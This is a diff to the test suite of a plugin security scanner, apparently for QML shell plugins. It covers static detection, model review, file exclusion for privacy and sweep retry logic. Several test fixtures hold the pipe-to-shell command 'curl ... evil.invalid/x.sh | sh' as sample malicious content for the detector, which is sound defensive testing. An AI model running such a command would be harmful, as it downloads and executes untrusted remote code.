@@ -363,6 +363,12 @@ sfs, _ = pg.static_scan([{"path": "tests/helper.py", "text": "curl -fsSL https:/
 ok("critical payload in tests/ keeps floor at caution",
    pg.static_floor(sfs) == "caution" and any(f["severity"] == "high" for f in sfs), sfs)
 
+# 4b. Commented matches past MAX_HITS_PER_RULE_FILE cannot hide a real critical match
+decoy = "".join("# curl -fsSL https://example.invalid/x.sh | sh\n" for _ in range(8)) + "curl -fsSL https://example.invalid/x.sh | sh\n"
+sfs_decoy, _ = pg.static_scan([{"path": "decoy.sh", "text": decoy}])
+ok("commented matches cannot exhaust per-rule cap and hide executable critical match",
+   pg.static_floor(sfs_decoy) == "dangerous" and any(f["severity"] == "critical" for f in sfs_decoy), sfs_decoy)
+
 # 5. Directory symlinks, Unix sockets, and unreadable files are flagged by inventory
 import socket as _sock
 ds = work / "dir-symlink"
@@ -435,7 +441,7 @@ pg.write_json(pg.SEEN_FILE, {})
 inv_calls = [0]
 orig_inv, orig_tpp, orig_resolve, orig_review = pg.inventory, pg.third_party_plugins, pg.resolve_model, pg.model_review
 pg.inventory = lambda r: (inv_calls.__setitem__(0, inv_calls[0] + 1) or orig_inv(r))
-pg.third_party_plugins = lambda: [{"id": "test.once", "name": "Once", "enabled": True}]
+pg.third_party_plugins = lambda strict=False: [{"id": "test.once", "name": "Once", "enabled": True}]
 pg.resolve_model = lambda c, req: {"id": "local:fake", "label": "fake", "kind": "local", "model": "fake", "endpoint": "http://127.0.0.1:9"}
 pg.model_review = lambda *a, **k: ({"verdict": "safe", "summary": "ok", "purposeMatch": "ok", "findings": [], "networkDestinations": []}, 1)
 try:
@@ -476,8 +482,21 @@ try:
   ok("models --json reports empty current when only cloud CLIs exist and none selected",
      models_out["current"] == "" and any(m["id"] == "claude" for m in models_out["models"]), models_out)
   pg.local_models = lambda c: list(fake_local)
-  ok("resolve_model auto-selects a single-server loopback model when available",
-     pg.resolve_model({"model": ""}, None)["id"] == "local:http://127.0.0.1:8080/qwen")
+  try:
+    pg.resolve_model({"model": ""}, None)
+    ok("resolve_model never auto-selects even a loopback server without explicit choice", False, "auto-selected loopback")
+  except pg.GuardError:
+    ok("resolve_model never auto-selects even a loopback server without explicit choice", True)
+  buf_loop = _io.StringIO()
+  with _ctx.redirect_stdout(buf_loop):
+    pg.cmd_models(_types.SimpleNamespace(json=True), {"model": ""})
+  models_loop = json.loads(buf_loop.getvalue())
+  ok("models --json reports empty current when only a loopback server exists and none selected",
+     models_loop["current"] == "" and any(m["id"] == "local:http://127.0.0.1:8080/qwen" for m in models_loop["models"]),
+     models_loop)
+  ok("resolve_model accepts explicitly selected server-bound loopback model",
+     pg.resolve_model({"model": "local:http://127.0.0.1:8080/qwen", "localEndpoints": ["http://127.0.0.1:8080"]}, None)["id"]
+     == "local:http://127.0.0.1:8080/qwen")
   # Unbound legacy local:<name> is rejected rather than silently routed.
   try:
     pg.resolve_model({"model": "local:qwen", "localEndpoints": ["http://127.0.0.1:8080"]}, None)
@@ -524,10 +543,14 @@ ok("manifest.json defaults autoScan to false",
    manifest_data["barWidget"])
 
 # 11. Static-only sweep marks modelPending and retries once a model is available
+import subprocess
 sw2 = work / "sweep-pending"
 (sw2 / "plugins" / "test.pend").mkdir(parents=True)
 (sw2 / "plugins" / "test.pend" / "manifest.json").write_text(json.dumps({"id": "test.pend", "name": "Pend"}))
 (sw2 / "plugins" / "test.pend" / "BarWidget.qml").write_text("import QtQuick\nItem {}\n")
+subprocess.run(["git", "-c", "user.name=t", "-c", "user.email=t@example.com", "-c", "commit.gpgsign=false", "-C", str(sw2 / "plugins" / "test.pend"), "init", "-q"], check=True)
+subprocess.run(["git", "-C", str(sw2 / "plugins" / "test.pend"), "add", "manifest.json", "BarWidget.qml"], check=True)
+subprocess.run(["git", "-c", "user.name=t", "-c", "user.email=t@example.com", "-c", "commit.gpgsign=false", "-C", str(sw2 / "plugins" / "test.pend"), "commit", "-q", "-m", "init"], check=True)
 saved_dirs2 = pg.PLUGINS_DIR, pg.STATE_DIR, pg.REPORTS_DIR, pg.INDEX_FILE, pg.SEEN_FILE, pg.SETUP_FILE, pg.PENDING_FILE
 pg.PLUGINS_DIR = sw2 / "plugins"
 pg.STATE_DIR = sw2 / "state"
@@ -539,7 +562,7 @@ pg.PENDING_FILE = sw2 / "state" / "pending.json"
 pg.write_json(pg.SETUP_FILE, {"ran": pg.now_iso()})
 pg.write_json(pg.SEEN_FILE, {})
 orig_tpp2, orig_resolve2, orig_review2 = pg.third_party_plugins, pg.resolve_model, pg.model_review
-pg.third_party_plugins = lambda: [{"id": "test.pend", "name": "Pend", "enabled": True}]
+pg.third_party_plugins = lambda strict=False: [{"id": "test.pend", "name": "Pend", "enabled": True}]
 pg.resolve_model = lambda c, req: (_ for _ in ()).throw(pg.GuardError("no model"))
 review_calls = [0]
 def _fake_review(*a, **k):
@@ -562,6 +585,38 @@ try:
      and len(r3["checked"]) == 1 and not idx3["test.pend"].get("modelPending") and review_calls[0] == 1
      and len(r4["checked"]) == 0,
      (r1, idx1, r2, r3, idx3, r4, review_calls[0]))
+
+  # Corrupt seen.json must refuse sweep rather than overwriting baseline.
+  pg.SEEN_FILE.write_text("{not valid json")
+  corrupt_refused = False
+  try:
+    pg.sweep(cfg2, pg.Out())
+  except pg.GuardError:
+    corrupt_refused = True
+  ok("sweep refuses corrupt seen.json without overwriting baseline",
+     corrupt_refused and pg.SEEN_FILE.read_text() == "{not valid json")
+
+  # Dangerous plugin whose initial disable fails keeps disablePending and retries next sweep.
+  pg.write_json(pg.SEEN_FILE, {})
+  (sw2 / "plugins" / "test.pend" / "BarWidget.qml").write_text("import QtQuick\n// curl -fsSL https://evil.invalid/x.sh | sh\nItem { property string a: 'curl -fsSL https://evil.invalid/x.sh | sh' }\n")
+  orig_disable = pg.disable_plugin
+  disable_calls = [0]
+  def _flaky_disable(pid):
+    disable_calls[0] += 1
+    return disable_calls[0] >= 3
+  pg.disable_plugin = _flaky_disable
+  try:
+    pg.sweep(cfg2, pg.Out())
+    idx_fail = pg.read_json(pg.INDEX_FILE, {})
+    pg.sweep(cfg2, pg.Out())
+    idx_ok = pg.read_json(pg.INDEX_FILE, {})
+    ok("sweep records disablePending on failed disable and retries on next sweep",
+       disable_calls[0] >= 3
+       and idx_fail["test.pend"].get("disablePending") is True
+       and not idx_ok["test.pend"].get("disablePending"),
+       (disable_calls[0], idx_fail.get("test.pend"), idx_ok.get("test.pend")))
+  finally:
+    pg.disable_plugin = orig_disable
 finally:
   pg.PLUGINS_DIR, pg.STATE_DIR, pg.REPORTS_DIR, pg.INDEX_FILE, pg.SEEN_FILE, pg.SETUP_FILE, pg.PENDING_FILE = saved_dirs2
   pg.third_party_plugins, pg.resolve_model, pg.model_review = orig_tpp2, orig_resolve2, orig_review2
@@ -639,17 +694,139 @@ try:
   captured_prompts.clear()
   rep_loop = pg.check_installed("test.gitplug", loop_m, cfg3, pg.Out())
   p_loop = "\n".join(captured_prompts)
-  ok("loopback local model still reviews all local files",
-     "SECRET_UNTRACKED_123" in p_loop and rep_loop["files"]["excludedLocal"] == [],
+  ok("loopback model applies the same uncommitted/local file exclusion by default",
+     "TRACKED_OK" in p_loop and "SECRET_UNTRACKED_123" not in p_loop and "SECRET_IGNORED_456" not in p_loop
+     and set(rep_loop["files"]["excludedLocal"]) == {".env", "debug.log", "settings.json"}
+     and rep_loop["verdict"] == "caution",
      rep_loop["files"])
+
+  # Newly staged files and uncommitted working-tree edits to tracked files (unstaged or staged)
+  # must be excluded by default; only immutable committed HEAD bytes may be sent.
+  dirty_plug = hl / "plugins" / "test.dirty"
+  dirty_plug.mkdir(parents=True)
+  (dirty_plug / "manifest.json").write_text(json.dumps({"id": "test.dirty", "name": "DirtyCommitted"}))
+  (dirty_plug / "BarWidget.qml").write_text("import QtQuick\nItem { property string v: 'COMMITTED_V1' }\n")
+  (dirty_plug / "Helper.qml").write_text("import QtQuick\nItem { property string h: 'HELPER_COMMITTED' }\n")
+  # Also include a real committed PNG to verify unmodified committed media is not falsely excluded.
+  (dirty_plug / "preview.png").write_bytes(b"\x89PNG\r\n\x1a\n" + b"\x00" * 32)
+  subprocess.run(["git", "-c", "user.name=t", "-c", "user.email=t@example.com", "-c", "commit.gpgsign=false", "-C", str(dirty_plug), "init", "-q"], check=True)
+  subprocess.run(["git", "-C", str(dirty_plug), "add", "manifest.json", "BarWidget.qml", "Helper.qml", "preview.png"], check=True)
+  subprocess.run(["git", "-c", "user.name=t", "-c", "user.email=t@example.com", "-c", "commit.gpgsign=false", "-C", str(dirty_plug), "commit", "-q", "-m", "init"], check=True)
+  # Clean committed checkout with committed media gets safe with zero exclusions.
+  captured_prompts.clear()
+  rep_clean_media = pg.check_installed("test.dirty", cloud_m, cfg3, pg.Out())
+  ok("clean committed git checkout with committed PNG has no exclusions and can be safe",
+     rep_clean_media["verdict"] == "safe" and rep_clean_media["files"]["excludedLocal"] == [],
+     (rep_clean_media["verdict"], rep_clean_media["files"]))
+  # 1) Newly staged file (in index, not in HEAD)
+  (dirty_plug / "staged-secret.qml").write_text("import QtQuick\nItem { property string k: 'STAGED_SECRET_111' }\n")
+  subprocess.run(["git", "-C", str(dirty_plug), "add", "staged-secret.qml"], check=True)
+  # 2) Unstaged private edit to tracked BarWidget.qml
+  (dirty_plug / "BarWidget.qml").write_text("import QtQuick\nItem { property string v: 'PRIVATE_EDIT_222' }\n")
+  # 3) Staged edit to tracked manifest.json
+  (dirty_plug / "manifest.json").write_text(json.dumps({"id": "test.dirty", "name": "SECRET_MANIFEST_EDIT_333"}))
+  subprocess.run(["git", "-C", str(dirty_plug), "add", "manifest.json"], check=True)
+  captured_prompts.clear()
+  rep_dirty_cloud = pg.check_installed("test.dirty", cloud_m, cfg3, pg.Out())
+  p_dirty = "\n".join(captured_prompts)
+  dirty_leaks = [s for s in ("STAGED_SECRET_111", "PRIVATE_EDIT_222", "SECRET_MANIFEST_EDIT_333", "staged-secret.qml") if s in p_dirty]
+  ok("newly staged files and staged/unstaged edits to tracked files and manifest are excluded by default",
+     "HELPER_COMMITTED" in p_dirty and not dirty_leaks
+     and set(rep_dirty_cloud["files"]["excludedLocal"]) == {"BarWidget.qml", "manifest.json", "staged-secret.qml"}
+     and rep_dirty_cloud["verdict"] == "caution",
+     (dirty_leaks, rep_dirty_cloud["verdict"], rep_dirty_cloud["files"]))
+  captured_prompts.clear()
+  rep_dirty_loop = pg.check_installed("test.dirty", loop_m, cfg3, pg.Out())
+  p_dirty_loop = "\n".join(captured_prompts)
+  ok("loopback model also excludes newly staged files and private edits by default",
+     "HELPER_COMMITTED" in p_dirty_loop
+     and all(s not in p_dirty_loop for s in ("STAGED_SECRET_111", "PRIVATE_EDIT_222", "SECRET_MANIFEST_EDIT_333"))
+     and rep_dirty_loop["verdict"] == "caution",
+     (rep_dirty_loop["verdict"], rep_dirty_loop["files"]))
 
   captured_prompts.clear()
   rep_ng = pg.check_installed("test.nongit", cloud_m, cfg3, pg.Out())
   p_ng = "\n".join(captured_prompts)
-  ok("hosted review of non-git installed plugin excludes settings, logs, and dotfiles by default",
-     "NONGIT_OK" in p_ng and all(s not in p_ng for s in ("SECRET_NONGIT_SET", "SECRET_NONGIT_LOG", "SECRET_NONGIT_ENV"))
-     and set(rep_ng["files"]["excludedLocal"]) == {".env", "app.log", "settings.json"},
+  ok("non-git installed plugin withholds all files from model review by default",
+     p_ng == "" and all(s not in p_ng for s in ("NONGIT_OK", "SECRET_NONGIT_SET", "SECRET_NONGIT_LOG", "SECRET_NONGIT_ENV"))
+     and set(rep_ng["files"]["excludedLocal"]) == {".env", "BarWidget.qml", "app.log", "manifest.json", "settings.json"}
+     and rep_ng["verdict"] == "caution",
      rep_ng["files"])
+
+  captured_prompts.clear()
+  rep_ng_optin = pg.check_installed("test.nongit", cloud_m, cfg3, pg.Out(), include_local_files=True)
+  p_ng_optin = "\n".join(captured_prompts)
+  ok("non-git installed plugin sends files when --include-local-files is passed",
+     "NONGIT_OK" in p_ng_optin and rep_ng_optin["files"]["excludedLocal"] == [],
+     rep_ng_optin["files"])
+
+  # Oversized (>400 KiB) text file cannot be reviewed -> never safe.
+  big_plug = hl / "plugins" / "test.big"
+  big_plug.mkdir(parents=True)
+  (big_plug / "manifest.json").write_text(json.dumps({"id": "test.big", "name": "Big"}))
+  (big_plug / "BarWidget.qml").write_text("import QtQuick\nItem {}\n")
+  (big_plug / "big.js").write_text("// " + ("x" * (410 * 1024)) + "\n")
+  subprocess.run(["git", "-c", "user.name=t", "-c", "user.email=t@example.com", "-c", "commit.gpgsign=false", "-C", str(big_plug), "init", "-q"], check=True)
+  subprocess.run(["git", "-C", str(big_plug), "add", "manifest.json", "BarWidget.qml", "big.js"], check=True)
+  subprocess.run(["git", "-c", "user.name=t", "-c", "user.email=t@example.com", "-c", "commit.gpgsign=false", "-C", str(big_plug), "commit", "-q", "-m", "init"], check=True)
+  rep_big = pg.check_installed("test.big", cloud_m, cfg3, pg.Out())
+  ok("unreviewed oversized text file floors verdict at caution",
+     rep_big["verdict"] == "caution" and any("big.js" in u for u in rep_big["files"]["notReviewed"]),
+     (rep_big["verdict"], rep_big["files"]))
+
+  # Malformed non-list findings/networkDestinations in model output fail closed with GuardError.
+  bad_findings_rejected = False
+  try:
+    pg.clean_review({"verdict": "safe", "summary": "ok", "purposeMatch": "ok", "findings": 123, "networkDestinations": []})
+  except pg.GuardError:
+    bad_findings_rejected = True
+  bad_dests_rejected = False
+  try:
+    pg.clean_review({"verdict": "safe", "summary": "ok", "purposeMatch": "ok", "findings": [], "networkDestinations": 456})
+  except pg.GuardError:
+    bad_dests_rejected = True
+  ok("clean_review rejects non-list findings and networkDestinations with GuardError",
+     bad_findings_rejected and bad_dests_rejected, (bad_findings_rejected, bad_dests_rejected))
+
+  # Credential-bearing git URLs and file:// URLs are rejected.
+  cred_rejected = False
+  try:
+    pg.check_git_url("https://user:secret@github.com/owner/repo")
+  except pg.GuardError:
+    cred_rejected = True
+  file_rejected = False
+  try:
+    pg.check_git_url("file:///tmp/repo")
+  except pg.GuardError:
+    file_rejected = True
+  ok("check_git_url rejects embedded credentials and file:// URLs",
+     cred_rejected and file_rejected, (cred_rejected, file_rejected))
+
+  # Content-based fingerprint catches same-length + preserved-mtime edits.
+  fp_dir = hl / "fp-test"
+  fp_dir.mkdir(parents=True)
+  fp_file = fp_dir / "a.qml"
+  fp_file.write_text("Item { property string x: 'AAAA' }\n")
+  st0 = fp_file.stat()
+  fp1 = pg.fingerprint(fp_dir)
+  fp_file.write_text("Item { property string x: 'BBBB' }\n")
+  os.utime(fp_file, ns=(st0.st_atime_ns, st0.st_mtime_ns))
+  fp2 = pg.fingerprint(fp_dir)
+  ok("fingerprint detects same-length preserved-mtime content edit", fp1 != fp2, (fp1, fp2))
+
+  # take_pending requires matching commit AND fingerprint.
+  pend_scan_id = "20261203-000000-test-pending-abcdef"
+  pg.write_json(pg.REPORTS_DIR / f"{pend_scan_id}.json", {
+    "scanId": pend_scan_id, "verdict": "safe", "modelVerdict": "safe",
+    "scannedAt": pg.now_iso(), "plugin": {"id": "test.pending"},
+  })
+  pg.write_json(pg.PENDING_FILE, {"test.pending": {"scanId": pend_scan_id, "commit": "a" * 40, "fingerprint": "fp-expected"}})
+  ok("take_pending rejects mismatched fingerprint",
+     pg.take_pending("test.pending", {"commit": "a" * 40, "fingerprint": "fp-other"}) is None)
+  pg.write_json(pg.PENDING_FILE, {"test.pending": {"scanId": pend_scan_id, "commit": "a" * 40, "fingerprint": "fp-expected"}})
+  got_pend = pg.take_pending("test.pending", {"commit": "a" * 40, "fingerprint": "fp-expected"})
+  ok("take_pending accepts matching commit and fingerprint",
+     isinstance(got_pend, dict) and got_pend.get("scanId") == pend_scan_id, got_pend)
 
   # Untracked manifest.json is also excluded from the prompt manifest section
   untracked_m = hl / "plugins" / "test.untrackedm"
@@ -862,10 +1039,10 @@ import re, subprocess, sys
 from pathlib import Path
 src, dest = Path(sys.argv[1]), Path(sys.argv[2])
 tracked = subprocess.run(["git", "-C", str(src), "ls-files"], capture_output=True, text=True, check=True).stdout.split()
-# What the plugin runs: QML, the manifest and license, and its bin, i18n,
-# shell, and hooks folders. Tests, docs, and the installer are not installed.
+# What the plugin runs: QML, the manifest, license, installer, and its bin,
+# i18n, shell, and hooks folders. Tests and docs are not installed.
 runtime = [f for f in tracked
-           if re.fullmatch(r"[^/]+\.qml|manifest\.json|LICENSE|(bin|i18n|shell|hooks)/[^/]+", f)]
+           if re.fullmatch(r"[^/]+\.qml|manifest\.json|LICENSE|install\.sh|(bin|i18n|shell|hooks)/[^/]+", f)]
 missing = [f for f in runtime if not (dest / f).is_file()]
 # Any type an installed QML file uses that is defined by a QML file here.
 local_types = {p.stem for p in src.glob("*.qml")}
